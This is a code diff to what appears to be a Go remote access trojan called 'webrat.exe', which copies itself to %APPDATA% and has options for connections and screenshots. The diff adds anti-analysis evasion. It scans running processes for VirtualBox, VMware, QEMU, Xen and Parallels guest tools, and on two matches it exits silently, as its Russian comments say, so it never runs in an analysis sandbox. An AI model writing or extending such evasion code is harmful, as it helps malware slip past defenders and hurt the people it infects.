@@ -48,6 +48,7 @@ var (
 	copyOn   = "0"
 	copyDir  = "%APPDATA%"
 	copyName = "webrat.exe"
+	vm       = "1"
 	conn     = "0"
 	newconn  = "0"
 	shot     = "0"
@@ -246,6 +247,36 @@ func msgBox(title, text string) {
 	t, _ := syscall.UTF16PtrFromString(text)
 	c, _ := syscall.UTF16PtrFromString(title)
 	procMessageBoxW.Call(0, uintptr(unsafe.Pointer(t)), uintptr(unsafe.Pointer(c)), 0x10|0x40000)
+}
+
+// ---- анти виртуал ----
+// Смотрим только процессы гостевых дополнений, без имён хоста и учёток.
+// Нужно минимум два совпадения, иначе это обычная машина.
+
+var vmProcs = []string{
+	"vboxservice.exe", "vboxtray.exe", "vboxcontrol.exe",
+	"vmtoolsd.exe", "vmwaretray.exe", "vmwareuser.exe",
+	"qemu-ga.exe", "xenservice.exe", "xensvc.exe",
+	"prl_tools.exe", "prl_cc.exe", "prl_disp.exe",
+	"vmsrvc.exe", "vmusrvc.exe",
+}
+
+func vmHit() bool {
+	out, err := exec.Command("tasklist", "/nh", "/fo", "csv").Output()
+	if err != nil {
+		return false
+	}
+	low := strings.ToLower(string(out))
+	n := 0
+	for _, p := range vmProcs {
+		if strings.Contains(low, p) {
+			n++
+			if n >= 2 {
+				return true
+			}
+		}
+	}
+	return false
 }
 
 // ---- пути и копирование ----
@@ -2100,10 +2131,19 @@ func handle(c cmd) {
 
 func main() {
 	elevated := false
+	skipVM := false
 	for _, a := range os.Args[1:] {
 		if a == "-elev" {
 			elevated = true
 		}
+		if a == "-novm" {
+			skipVM = true
+		}
+	}
+
+	// виртуалка: молча выходим, ничего не оставляя
+	if vm == "1" && !skipVM && vmHit() {
+		return
 	}
 
 	if admin == "1" && !isAdmin() {
